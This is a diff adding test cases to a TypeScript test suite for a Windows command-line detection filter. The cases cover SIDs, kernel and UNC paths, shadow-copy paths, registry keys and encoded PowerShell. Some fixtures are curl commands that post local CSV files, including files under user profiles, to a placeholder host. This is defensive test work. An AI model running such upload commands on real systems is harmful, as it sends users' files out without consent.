@@ -31,8 +31,13 @@ const pairs = (list: Pair[], holds: (a: AiEvent, b: AiEvent) => boolean): string
   });
 const oneAct = (a: AiEvent, b: AiEvent): boolean => actOf(a) === actOf(b);
 const twoActs = (a: AiEvent, b: AiEvent): boolean => actOf(a) !== actOf(b);
+const isUnread = (error: unknown): boolean =>
+  error instanceof NotSentHere && error.reason === "filter_failed";
 const oneText = (a: AiEvent, b: AiEvent): boolean => textOf(a) === textOf(b);
 
+/** A script that a line gives encoded, after this lead. */
+const SCRIPT = (lead: string, script = "Get-Date"): AiEvent =>
+  shell(`pwsh ${lead}enc ${Buffer.from(script, "utf16le").toString("base64")}`);
 const image = (path: string): AiEvent => shell("", { image_file_name: path, process_name: "" });
 /** What one person does on one computer: the names of the event's own are all that changes. */
 const who = (user: string, computer: string, n: number, address: string): AiEvent => ({
@@ -98,6 +103,11 @@ const SAME: Pair[] = [
     "two SIDs of a kind in a line",
     shell("tool.exe S-1-5-21-1-2-3-1101"),
     shell("tool.exe S-1-5-21-9-8-7-2202"),
+  ],
+  [
+    "two accounts of a fixed number, which are no groups",
+    shell("tool.exe S-1-5-21-1-2-3-500"),
+    shell("tool.exe S-1-5-21-9-8-7-501"),
   ],
   [
     "two profiles the program runs from",
@@ -170,6 +180,22 @@ const SAME_TEXT: Pair[] = [
     shell("tool.exe qzbravo@h.example"),
   ],
   ["another drive", shell("type D:\\a.txt"), shell("type E:\\a.txt")],
+  // A group that every Windows or every domain has names nobody, and which one it is changes what is done.
+  [
+    "two groups of Windows' own that have no name of their own here",
+    shell("tool.exe S-1-5-32-568"),
+    shell("tool.exe S-1-5-32-569"),
+  ],
+  [
+    "one group of two domains",
+    shell("tool.exe S-1-5-21-1-2-3-512"),
+    shell("tool.exe S-1-5-21-9-8-7-512"),
+  ],
+  [
+    "two groups of Windows' own in a logon",
+    logon({ user_uid: "S-1-5-2" }),
+    logon({ user_uid: "S-1-5-3" }),
+  ],
   [
     "another profile named in the line",
     shell("type C:\\Users\\qzalpha\\a.txt"),
@@ -198,6 +224,62 @@ const SAME_TEXT: Pair[] = [
     "two logon types outside the schema",
     logon({ logon_type_id: 77 }),
     logon({ logon_type_id: 78 }),
+  ],
+  // What the filter writes as one, being the same path or key for Windows, was typed in two ways.
+  [
+    "a path of the network and the same behind the kernel's signs",
+    shell("dir \\\\qz-host-a\\q"),
+    shell("dir \\\\?\\UNC\\qz-host-a\\q"),
+  ],
+  [
+    "two computers behind the kernel's signs",
+    shell("dir \\\\?\\UNC\\qz-host-a\\q"),
+    shell("dir \\\\?\\UNC\\qz-host-b\\q"),
+  ],
+  [
+    "a volume of the kernel's and the same behind its root",
+    shell("dir \\Device\\HarddiskVolume3\\q"),
+    shell("dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolume3\\q"),
+  ],
+  [
+    "two volumes behind the kernel's root",
+    shell("dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolume3\\q"),
+    shell("dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolume4\\q"),
+  ],
+  [
+    "two volumes by their numbers",
+    shell("dir \\\\?\\Volume{0a1b2c3d-1111-2222-3333-444455556666}\\q"),
+    shell("dir \\\\?\\Volume{0a1b2c3d-1111-2222-3333-444455556667}\\q"),
+  ],
+  [
+    "two shadow copies of numbers the list lacks",
+    shell("dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy12\\q"),
+    shell("dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy13\\q"),
+  ],
+  [
+    "a key with one separator or the other",
+    shell("powershell HKCU:\\Software\\qz"),
+    shell("powershell HKCU:/Software/qz"),
+  ],
+  [
+    "a key with a separator after its colon and with none",
+    shell("powershell HKCU:\\Software\\qz"),
+    shell("powershell HKCU:Software\\qz"),
+  ],
+  [
+    "two keys nobody knows, with slashes",
+    shell("powershell HKCU:/Software/qzalpha"),
+    shell("powershell HKCU:/Software/qzbravo"),
+  ],
+  [
+    "two files after the sign",
+    shell("curl -d @C:\\qzalpha\\a.csv https://h.example/"),
+    shell("curl -d @C:\\qzbravo\\a.csv https://h.example/"),
+  ],
+  [
+    "two profiles after the sign",
+    shell("curl -d @C:\\Users\\qzalpha\\a.csv https://h.example/"),
+    shell("curl -d @C:\\Users\\qzbravo\\a.csv https://h.example/"),
   ],
   [
     "two status codes the list lacks",
@@ -303,6 +385,25 @@ const DIFFERENT: Pair[] = [
     logon({ status_code: "", status_detail: "0xc000006a" }),
   ],
   ["a blank here or there", shell("tool.exe qza b"), shell("tool.exe qz ab")],
+  [
+    "a path with the kernel's signs and without",
+    shell("dir C:\\Windows\\Temp"),
+    shell("dir \\\\?\\C:\\Windows\\Temp"),
+  ],
+  ["a file with the sign and without", shell("curl -d @C:\\a.csv"), shell("curl -d C:\\a.csv")],
+  ["a script after one hyphen and after two", SCRIPT("-"), SCRIPT("--")],
+  ["two scripts after two hyphens", SCRIPT("--"), SCRIPT("--", "Get-Process")],
+  ["two groups of Windows' own", shell("tool.exe S-1-5-32-544"), shell("tool.exe S-1-5-32-545")],
+  [
+    "two groups of Windows' own, after a star",
+    shell("tool.exe *S-1-1-0"),
+    shell("tool.exe *S-1-5-11"),
+  ],
+  [
+    "two groups of a domain",
+    shell("tool.exe S-1-5-21-1-2-3-512"),
+    shell("tool.exe S-1-5-21-1-2-3-513"),
+  ],
   ["the classes", shell(""), connection({ image_file_name: "C:\\Windows\\System32\\cmd.exe" })],
 ];
 
@@ -377,6 +478,7 @@ describe("aifilter_ac_007 (the act)", () => {
     const merged: string[] = [];
     let tried = 0;
     let free = 0;
+    let unread = 0;
     for (const [k, v] of vectors().entries())
       for (const typed of [v.line, v.expected]) {
         const act = actOf(shell(typed));
@@ -396,13 +498,16 @@ describe("aifilter_ac_007 (the act)", () => {
           try {
             if (actOf(shell(changed)) === act) merged.push(`vector ${k}, character ${i}`);
           } catch (error) {
-            merged.push(`vector ${k}, character ${i} (${told(error)})`);
+            // A script that is no base64 any more gives no text, and so no act to stand behind.
+            if (isUnread(error)) unread += 1;
+            else merged.push(`vector ${k}, character ${i} (${told(error)})`);
           }
         }
       }
     expect(merged).toEqual([]);
     expect(tried).toBeGreaterThan(8000);
     expect(free).toBeLessThan(0.1 * tried);
+    expect(unread).toBeLessThan(0.01 * tried);
   });
 
   test("aifilter_ac_007 (the act): one word or another at a blank of a vector is another act", () => {
@@ -420,7 +525,7 @@ describe("aifilter_ac_007 (the act)", () => {
           if (act("systeminfo") === act("tasklist")) merged.push(`vector ${k}, two of the list`);
           if (act("qzalpha") === act("qzbravo")) merged.push(`vector ${k}, two of nobody`);
         } catch (error) {
-          merged.push(`vector ${k} (${told(error)})`);
+          if (!isUnread(error)) merged.push(`vector ${k} (${told(error)})`);
         }
       }
     }
